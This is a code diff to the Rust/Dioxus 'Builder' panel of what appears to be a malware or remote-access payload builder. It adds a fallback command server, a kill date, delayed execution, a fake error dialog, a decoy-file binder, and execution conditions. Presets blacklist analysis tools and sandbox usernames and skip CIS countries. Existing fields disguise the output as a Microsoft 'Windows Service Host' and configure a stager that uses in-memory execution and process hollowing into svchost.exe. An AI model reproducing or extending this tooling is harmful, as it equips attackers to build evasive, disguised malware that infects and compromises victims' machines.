@@ -1,6 +1,6 @@
 use crate::auth_state::AuthState;
 use dioxus::prelude::*;
-use lucide_dioxus::{Check, X, Download};
+use lucide_dioxus::{Download, ChevronDown, ChevronRight};
 use shared::models::builder::BuildRecord;
 use crate::views::PremiumStyles;
 
@@ -9,9 +9,14 @@ mod components;
 mod utils;
 mod validation;
 
-use components::ValidatedField;
-use utils::fmt_size;
 use validation::*;
+
+#[derive(Clone, Debug, serde::Serialize, serde::Deserialize, PartialEq)]
+pub struct UiCondition {
+    pub ctype: String,
+    pub action: String,
+    pub value: String,
+}
 
 #[component]
 pub fn Builder() -> Element {
@@ -29,6 +34,21 @@ pub fn Builder() -> Element {
     let jitter_pct = use_signal(|| "20".to_string());
     let mut build_target = use_signal(|| "windows-x64".to_string());
 
+    let mut fallback_ip = use_signal(|| "".to_string());
+    let mut fallback_port = use_signal(|| "".to_string());
+    let mut fallback_collapsed = use_signal(|| true);
+
+    let mut enable_kill_date = use_signal(|| false);
+    let mut kill_date_str = use_signal(|| "".to_string());
+
+    let mut enable_delay = use_signal(|| false);
+    let mut delay_secs_str = use_signal(|| "".to_string());
+
+    let mut enable_msgbox = use_signal(|| false);
+    let mut msgbox_title_str = use_signal(|| "Error".to_string());
+    let mut msgbox_message_str = use_signal(|| "".to_string());
+    let mut msgbox_icon_str = use_signal(|| "error".to_string());
+
     // PE Metadata
     let mut pe_desc = use_signal(|| "Windows Service Host".to_string());
     let mut pe_product = use_signal(|| "Microsoft Windows".to_string());
@@ -37,17 +57,22 @@ pub fn Builder() -> Element {
     let mut pe_icon = use_signal(|| "".to_string());
     let mut pe_metadata_collapsed = use_signal(|| true);
 
+    // Execution Conditions
+    let mut conditions = use_signal(|| Vec::<UiCondition>::new());
+    let mut conditions_collapsed = use_signal(|| true);
+
     // Stager Config
     let mut stager_url = use_signal(|| "http://127.0.0.1:8081/api/payload".to_string());
+    let mut bound_file = use_signal(|| String::new());
     let mut payload_key = use_signal(|| {
         let u = uuid::Uuid::new_v4().simple().to_string();
         // Replace the last character with 'X' so it is guaranteed to NOT be valid hex.
         // This ensures stager's build.rs treats it as a 32-byte ASCII string rather than 16-byte hex.
         format!("{}X", &u[..31])
     });
-    let mut stager_exec = use_signal(|| "memexec".to_string());
-    let mut hollow_target = use_signal(|| "C:\\Windows\\System32\\svchost.exe".to_string());
-    let mut stager_debug = use_signal(|| false);
+    let stager_exec = use_signal(|| "memexec".to_string());
+    let hollow_target = use_signal(|| "C:\\Windows\\System32\\svchost.exe".to_string());
+    let stager_debug = use_signal(|| false);
 
     // Build history
     let mut builds = use_signal(Vec::<BuildRecord>::new);
@@ -65,6 +90,9 @@ pub fn Builder() -> Element {
                 {
                     if let Some(v) = map.get("stager_url") {
                         stager_url.set(v.clone());
+                    }
+                    if let Some(v) = map.get("bound_file") {
+                        bound_file.set(v.clone());
                     }
                     if let Some(v) = map.get("payload_key") {
                         payload_key.set(v.clone());
@@ -99,13 +127,49 @@ pub fn Builder() -> Element {
         let sleep = sleep_interval().clone();
         let jitter = jitter_pct().clone();
         let target = build_target().clone();
+        let f_ip = fallback_ip().clone();
+        let f_port = fallback_port().clone();
         let desc = pe_desc().clone();
         let product = pe_product().clone();
         let company = pe_company().clone();
         let version = pe_version().clone();
         let icon = pe_icon().clone();
 
+        let kill_date_timestamp = if enable_kill_date() {
+            if !kill_date_str().is_empty() {
+                use chrono::TimeZone;
+                chrono::NaiveDate::parse_from_str(&kill_date_str(), "%Y-%m-%d")
+                    .ok()
+                    .and_then(|d| d.and_hms_opt(0, 0, 0))
+                    .map(|dt| chrono::Utc.from_utc_datetime(&dt).timestamp() as u64)
+            } else {
+                Some(0)
+            }
+        } else {
+            None
+        };
+
+        let delay_execution_secs = if enable_delay() && !delay_secs_str().is_empty() {
+            delay_secs_str().parse::<u64>().ok()
+        } else {
+            None
+        };
+
+        let m_title = if enable_msgbox() { Some(msgbox_title_str()) } else { None };
+        let m_message = if enable_msgbox() { Some(msgbox_message_str()) } else { None };
+        let m_icon = if enable_msgbox() { Some(msgbox_icon_str()) } else { None };
+
+        let conds: Vec<serde_json::Value> = conditions.read().iter().map(|c| {
+            serde_json::json!({
+                "ctype": c.ctype,
+                "action": c.action,
+                "value": c.value
+            })
+        }).collect();
+        let final_conds = if conds.is_empty() { None } else { Some(conds) };
+
         let s_url = stager_url().clone();
+        let b_file = bound_file().clone();
         let s_key = if build_stager_too {
             let key = uuid::Uuid::new_v4().simple().to_string();
             payload_key.set(key.clone());
@@ -131,6 +195,7 @@ pub fn Builder() -> Element {
             if build_stager_too {
                 let mut map = std::collections::HashMap::new();
                 map.insert("stager_url".to_string(), s_url.clone());
+                map.insert("bound_file".to_string(), b_file.clone());
                 map.insert("payload_key".to_string(), s_key.clone());
                 let _ = client
                     .put(format!("{}/api/settings", AuthState::api_url()))
@@ -158,6 +223,8 @@ pub fn Builder() -> Element {
                     "sleep_interval": sleep,
                     "jitter_pct": jitter,
                     "build_target": target,
+                    "fallback_ip": f_ip,
+                    "fallback_port": f_port,
                     "pe_desc": desc,
                     "pe_product": product,
                     "pe_company": company,
@@ -165,10 +232,17 @@ pub fn Builder() -> Element {
                     "pe_icon": icon,
                     "build_stager_too": build_stager_too,
                     "stager_url": s_url,
+                    "bound_file": if b_file.trim().is_empty() { serde_json::Value::Null } else { serde_json::Value::String(b_file.trim().to_string()) },
                     "payload_key": s_key,
                     "stager_exec": s_exec,
                     "hollow_target": s_hollow_target,
                     "stager_debug": s_debug,
+                    "kill_date": kill_date_timestamp,
+                    "delay_execution": delay_execution_secs,
+                    "msgbox_title": m_title,
+                    "msgbox_message": m_message,
+                    "msgbox_icon": m_icon,
+                    "conditions": final_conds,
                 }))
                 .send()
                 .await;
@@ -283,15 +357,23 @@ pub fn Builder() -> Element {
     let hollow_val = hollow_target.read();
     let hollow_target_err = validate_hollow_target(&hollow_val, stager_exec.read().as_str() == "hollowing");
 
+    let fallback_ip_val = fallback_ip.read();
+    let fallback_ip_err = validate_optional_ip_or_domain(&fallback_ip_val);
+
+    let fallback_port_val = fallback_port.read();
+    let fallback_port_err = validate_optional_port(&fallback_port_val);
+
     let is_client_valid = server_ip_err.is_none()
         && server_port_err.is_none()
         && server_name_err.is_none()
         && sleep_interval_err.is_none()
         && jitter_pct_err.is_none()
         && pe_version_err.is_none()
-        && pe_icon_err.is_none();
+        && pe_icon_err.is_none()
+        && fallback_ip_err.is_none()
+        && fallback_port_err.is_none();
 
-    let is_stager_valid = is_client_valid
+    let _is_stager_valid = is_client_valid
         && stager_url_err.is_none()
         && payload_key_err.is_none()
         && hollow_target_err.is_none();
@@ -342,6 +424,54 @@ pub fn Builder() -> Element {
                                     class: "w-full px-2 py-1.5 rounded text-[11px] font-mono bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
                                 }
                             }
+                            // Fallback Connection Collapsible
+                            div {
+                                class: "flex items-center gap-1 cursor-pointer select-none py-1.5 hover:opacity-80 transition-opacity",
+                                onclick: move |_| fallback_collapsed.set(!fallback_collapsed()),
+                                if fallback_collapsed() {
+                                    ChevronRight { size: 12, class: "text-[var(--text-secondary)]" }
+                                } else {
+                                    ChevronDown { size: 12, class: "text-[var(--text-secondary)]" }
+                                }
+                                span { class: "text-[10px] font-semibold uppercase tracking-wider text-[var(--text-secondary)]", "Fallback Connection" }
+                            }
+
+                            if !fallback_collapsed() {
+                                div { class: "flex flex-col gap-3 p-2 rounded bg-[rgba(255,255,255,0.01)] border border-[var(--border-subtle)]",
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Fallback IP / DNS (optional)" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{fallback_ip}",
+                                            placeholder: "backup.domain.local",
+                                            disabled: is_building(),
+                                            oninput: move |e| fallback_ip.set(e.value().clone()),
+                                            class: format!("w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border text-[var(--text-primary)] outline-none focus:border-[var(--accent)] {}",
+                                                if fallback_ip_err.is_some() { "border-red-500/50" } else { "border-[var(--border-subtle)]" }
+                                            ),
+                                        }
+                                        if let Some(err) = fallback_ip_err {
+                                            span { class: "text-[8px] text-red-400 mt-0.5 block", "{err}" }
+                                        }
+                                    }
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Fallback Port (optional)" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{fallback_port}",
+                                            placeholder: "443",
+                                            disabled: is_building(),
+                                            oninput: move |e| fallback_port.set(e.value().clone()),
+                                            class: format!("w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border text-[var(--text-primary)] outline-none focus:border-[var(--accent)] {}",
+                                                if fallback_port_err.is_some() { "border-red-500/50" } else { "border-[var(--border-subtle)]" }
+                                            ),
+                                        }
+                                        if let Some(err) = fallback_port_err {
+                                            span { class: "text-[8px] text-red-400 mt-0.5 block", "{err}" }
+                                        }
+                                    }
+                                }
+                            }
                             div {
                                 label { class: "text-[10px] font-medium text-[var(--text-secondary)] uppercase mb-1 block", "Sleep Interval (sec)" }
                                 input {
@@ -362,7 +492,7 @@ pub fn Builder() -> Element {
                             div {
                                 label { class: "text-[10px] font-medium text-[var(--text-secondary)] uppercase mb-1 block", "Target OS" }
                                 div { class: "flex gap-1",
-                                    for target in ["windows-x64", "windows-x86", "linux-x64"] {
+                                    for target in ["windows-x64", "windows-x86", "linux-x64", "macos-x64"] {
                                         {
                                             let is_active = build_target() == target;
                                             rsx! {
@@ -413,7 +543,7 @@ pub fn Builder() -> Element {
                                             value: "{pe_product}",
                                             disabled: is_building(),
                                             oninput: move |e| pe_product.set(e.value().clone()),
-                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none",
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
                                         }
                                     }
                                     div {
@@ -423,11 +553,283 @@ pub fn Builder() -> Element {
                                             value: "{pe_company}",
                                             disabled: is_building(),
                                             oninput: move |e| pe_company.set(e.value().clone()),
-                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none",
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                        }
+                                    }
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "File Version" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{pe_version}",
+                                            disabled: is_building(),
+                                            oninput: move |e| pe_version.set(e.value().clone()),
+                                            class: format!("w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border text-[var(--text-primary)] outline-none focus:border-[var(--accent)] {}",
+                                                if pe_version_err.is_some() { "border-red-500/50" } else { "border-[var(--border-subtle)]" }
+                                            ),
+                                        }
+                                        if let Some(err) = pe_version_err {
+                                            span { class: "text-[8px] text-red-400 mt-0.5 block", "{err}" }
+                                        }
+                                    }
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Icon Path (.ico)" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{pe_icon}",
+                                            disabled: is_building(),
+                                            placeholder: "e.g., C:\\assets\\app.ico",
+                                            oninput: move |e| pe_icon.set(e.value().clone()),
+                                            class: format!("w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border text-[var(--text-primary)] outline-none focus:border-[var(--accent)] {}",
+                                                if pe_icon_err.is_some() { "border-red-500/50" } else { "border-[var(--border-subtle)]" }
+                                            ),
+                                        }
+                                        if let Some(err) = pe_icon_err {
+                                            span { class: "text-[8px] text-red-400 mt-0.5 block", "{err}" }
                                         }
                                     }
                                 }
                             }
+                            
+                            // File Binder
+                            div {
+                                label { class: "text-[10px] font-medium text-[var(--text-secondary)] uppercase mb-1 block", "File Binder (Optional)" }
+                                input {
+                                    r#type: "text",
+                                    value: "{bound_file}",
+                                    disabled: is_building(),
+                                    placeholder: "e.g., C:\\assets\\decoy.pdf",
+                                    oninput: move |e| bound_file.set(e.value().clone()),
+                                    class: "w-full px-2 py-1.5 rounded text-[11px] font-mono bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                }
+                            }
+
+                            // Self-destruct checklist
+                            label { class: "flex items-center gap-2 cursor-pointer select-none",
+                                input {
+                                    r#type: "checkbox",
+                                    class: "custom-checkbox",
+                                    checked: enable_kill_date(),
+                                    onchange: move |e| enable_kill_date.set(e.checked()),
+                                }
+                                span { class: "text-[11px] font-medium text-[var(--text-primary)]", "Enable self-destruct" }
+                            }
+                            
+                            if enable_kill_date() {
+                                div { class: "flex flex-col gap-1.5 p-2 rounded bg-[rgba(255,255,255,0.01)] border border-[var(--border-subtle)]",
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Kill Date (optional)" }
+                                        input {
+                                            r#type: "date",
+                                            value: "{kill_date_str}",
+                                            disabled: is_building(),
+                                            oninput: move |e| kill_date_str.set(e.value().clone()),
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                        }
+                                    }
+                                }
+                            }
+
+                            // Delayed Execution checklist
+                            label { class: "flex items-center gap-2 cursor-pointer select-none",
+                                input {
+                                    r#type: "checkbox",
+                                    class: "custom-checkbox",
+                                    checked: enable_delay(),
+                                    onchange: move |e| enable_delay.set(e.checked()),
+                                }
+                                span { class: "text-[11px] font-medium text-[var(--text-primary)]", "Delayed Execution" }
+                            }
+                            
+                            if enable_delay() {
+                                div { class: "flex flex-col gap-1.5 p-2 rounded bg-[rgba(255,255,255,0.01)] border border-[var(--border-subtle)]",
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Delay (seconds)" }
+                                        input {
+                                            r#type: "number",
+                                            min: "1",
+                                            value: "{delay_secs_str}",
+                                            placeholder: "e.g., 30",
+                                            disabled: is_building(),
+                                            oninput: move |e| delay_secs_str.set(e.value().clone()),
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                        }
+                                    }
+                                }
+                            }
+
+                            // Error Message checklist
+                            label { class: "flex items-center gap-2 cursor-pointer select-none",
+                                input {
+                                    r#type: "checkbox",
+                                    class: "custom-checkbox",
+                                    checked: enable_msgbox(),
+                                    onchange: move |e| enable_msgbox.set(e.checked()),
+                                }
+                                span { class: "text-[11px] font-medium text-[var(--text-primary)]", "Error Message" }
+                            }
+                            
+                            if enable_msgbox() {
+                                div { class: "flex flex-col gap-1.5 p-2 rounded bg-[rgba(255,255,255,0.01)] border border-[var(--border-subtle)]",
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Title" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{msgbox_title_str}",
+                                            placeholder: "Error",
+                                            disabled: is_building(),
+                                            oninput: move |e| msgbox_title_str.set(e.value().clone()),
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                        }
+                                    }
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Message" }
+                                        input {
+                                            r#type: "text",
+                                            value: "{msgbox_message_str}",
+                                            placeholder: "The application failed to initialize.",
+                                            disabled: is_building(),
+                                            oninput: move |e| msgbox_message_str.set(e.value().clone()),
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                        }
+                                    }
+                                    div {
+                                        label { class: "text-[9px] text-[var(--text-secondary)] block mb-0.5", "Icon" }
+                                        select {
+                                            value: "{msgbox_icon_str}",
+                                            disabled: is_building(),
+                                            onchange: move |e| msgbox_icon_str.set(e.value().clone()),
+                                            class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-[var(--bg-card)] border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                            option { value: "error", "Error" }
+                                            option { value: "warning", "Warning" }
+                                            option { value: "info", "Information" }
+                                        }
+                                    }
+                                }
+                            }
+                            
+                            // Execution Conditions checklist
+                            div {
+                                class: "flex items-center gap-1 cursor-pointer select-none py-1.5 hover:opacity-80 transition-opacity",
+                                onclick: move |_| conditions_collapsed.set(!conditions_collapsed()),
+                                if conditions_collapsed() {
+                                    ChevronRight { size: 12, class: "text-[var(--text-secondary)]" }
+                                } else {
+                                    ChevronDown { size: 12, class: "text-[var(--text-secondary)]" }
+                                }
+                                span { class: "text-[10px] font-semibold uppercase tracking-wider text-[var(--text-secondary)]", "Execution Conditions" }
+                            }
+
+                            if !conditions_collapsed() {
+                                div { class: "flex flex-col gap-2 p-2 rounded bg-[rgba(255,255,255,0.01)] border border-[var(--border-subtle)]",
+                                    
+                                    // Presets Row
+                                    div { class: "flex gap-1 flex-wrap mb-1",
+                                        button {
+                                            class: "px-1.5 py-0.5 rounded-sm text-[8px] font-medium bg-[var(--surface-hover)] text-[var(--text-secondary)] hover:text-[var(--text-primary)] border border-[var(--border-subtle)] cursor-pointer outline-none transition-colors",
+                                            disabled: is_building(),
+                                            onclick: move |_| {
+                                                conditions.write().push(UiCondition {
+                                                    ctype: "ProcessName".into(),
+                                                    action: "Blacklist".into(),
+                                                    value: "wireshark.exe, procmon.exe, x64dbg.exe, procexp.exe, processhacker.exe, fiddler.exe, dumpcap.exe, tcpview.exe, autoruns.exe".into(),
+                                                });
+                                            },
+                                            "Load Anti-Analysis"
+                                        }
+                                        button {
+                                            class: "px-1.5 py-0.5 rounded-sm text-[8px] font-medium bg-[var(--surface-hover)] text-[var(--text-secondary)] hover:text-[var(--text-primary)] border border-[var(--border-subtle)] cursor-pointer outline-none transition-colors",
+                                            disabled: is_building(),
+                                            onclick: move |_| {
+                                                conditions.write().push(UiCondition {
+                                                    ctype: "Username".into(),
+                                                    action: "Blacklist".into(),
+                                                    value: "sandbox, virus, malware, test, WDAGUtilityAccount, vmware, vbox, user".into(),
+                                                });
+                                            },
+                                            "Load Sandboxes"
+                                        }
+                                        button {
+                                            class: "px-1.5 py-0.5 rounded-sm text-[8px] font-medium bg-[var(--surface-hover)] text-[var(--text-secondary)] hover:text-[var(--text-primary)] border border-[var(--border-subtle)] cursor-pointer outline-none transition-colors",
+                                            disabled: is_building(),
+                                            onclick: move |_| {
+                                                conditions.write().push(UiCondition {
+                                                    ctype: "Country".into(),
+                                                    action: "Blacklist".into(),
+                                                    value: "RU, BY, KZ, AM, KG, AZ, TJ, UZ, MD".into(),
+                                                });
+                                            },
+                                            "Load CIS Countries"
+                                        }
+                                    }
+
+                                    for (i, cond) in conditions.read().iter().enumerate() {
+                                        div { class: "flex gap-1 items-start", key: "{i}",
+                                            div { class: "flex flex-col gap-1 w-1/3",
+                                                select {
+                                                    value: "{cond.ctype}",
+                                                    disabled: is_building(),
+                                                    onchange: move |e| {
+                                                        let mut list = conditions.write();
+                                                        list[i].ctype = e.value().clone();
+                                                    },
+                                                    class: "w-full px-1.5 py-1 rounded-sm text-[9px] bg-[var(--bg-card)] border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                                    option { value: "Hostname", "Hostname" }
+                                                    option { value: "Username", "Username" }
+                                                    option { value: "Domain", "Domain" }
+                                                    option { value: "ProcessName", "Process Name" }
+                                                    option { value: "FilePath", "File Path" }
+                                                    option { value: "Country", "Country" }
+                                                }
+                                                select {
+                                                    value: "{cond.action}",
+                                                    disabled: is_building(),
+                                                    onchange: move |e| {
+                                                        let mut list = conditions.write();
+                                                        list[i].action = e.value().clone();
+                                                    },
+                                                    class: "w-full px-1.5 py-1 rounded-sm text-[9px] bg-[var(--bg-card)] border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)]",
+                                                    option { value: "Whitelist", "Whitelist" }
+                                                    option { value: "Blacklist", "Blacklist" }
+                                                }
+                                            }
+                                            div { class: "flex-1 flex flex-col gap-1",
+                                                input {
+                                                    r#type: "text",
+                                                    value: "{cond.value}",
+                                                    placeholder: "e.g., val1, val2",
+                                                    disabled: is_building(),
+                                                    oninput: move |e| {
+                                                        let mut list = conditions.write();
+                                                        list[i].value = e.value().clone();
+                                                    },
+                                                    class: "w-full px-1.5 py-1 rounded-sm text-[10px] bg-transparent border border-[var(--border-subtle)] text-[var(--text-primary)] outline-none focus:border-[var(--accent)] h-[44px]",
+                                                }
+                                            }
+                                            button {
+                                                class: "p-1 rounded bg-red-500/10 text-red-400 hover:bg-red-500/20 cursor-pointer border-none outline-none mt-[4px]",
+                                                onclick: move |_| {
+                                                    conditions.write().remove(i);
+                                                },
+                                                lucide_dioxus::Trash2 { size: 12 }
+                                            }
+                                        }
+                                    }
+                                    
+                                    button {
+                                        class: "mt-1 w-full py-1 rounded-sm text-[9px] font-medium bg-[var(--surface-hover)] text-[var(--text-secondary)] hover:text-[var(--text-primary)] border border-dashed border-[var(--border-subtle)] cursor-pointer outline-none transition-colors",
+                                        onclick: move |_| {
+                                            conditions.write().push(UiCondition {
+                                                ctype: "Hostname".into(),
+                                                action: "Whitelist".into(),
+                                                value: "".into(),
+                                            });
+                                        },
+                                        disabled: is_building(),
+                                        "+ Add Condition"
+                                    }
+                                }
+                            }
+
                         }
                     }
                     
